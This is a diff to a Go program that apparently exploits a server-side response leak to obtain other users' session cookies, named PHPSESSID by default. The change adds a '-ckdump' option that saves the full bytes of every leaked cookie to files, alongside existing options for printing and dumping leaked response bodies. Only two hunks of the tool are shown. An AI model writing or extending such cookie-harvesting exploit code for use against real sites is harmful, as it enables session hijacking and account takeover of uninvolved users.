@@ -570,6 +570,7 @@ func main() {
 	rotate := flag.Bool("rotate", true, "send the worker-rotation request first")
 	rotSize := flag.Int("rotsize", 3000, "field size of the rotation request in bytes")
 	show := flag.Bool("show", false, "print the leading cookie bytes")
+	ckDump := flag.String("ckdump", "", "write every leaked cookie's full bytes to this path plus -<pair>-<len>.bin")
 	dump := flag.String("dump", "", "write the producer and consumer bodies to this prefix")
 	body := flag.String("body", "", "write the last pair's response bodies to this prefix")
 	sname := flag.String("sname", "PHPSESSID", "session field and cookie name")
@@ -717,6 +718,9 @@ func main() {
 		}
 		ck := cookieValue(craw)
 		base, hits := chunkBase(ck)
+		if *ckDump != "" && len(ck) > 32 {
+			_ = os.WriteFile(fmt.Sprintf("%s-%d-%d.bin", *ckDump, p, len(ck)), ck, 0o644)
+		}
 		if *body != "" && p == *pairs-1 {
 			_ = os.WriteFile(*body+".pro", praw, 0o644)
 			_ = os.WriteFile(*body+".con", craw, 0o644)
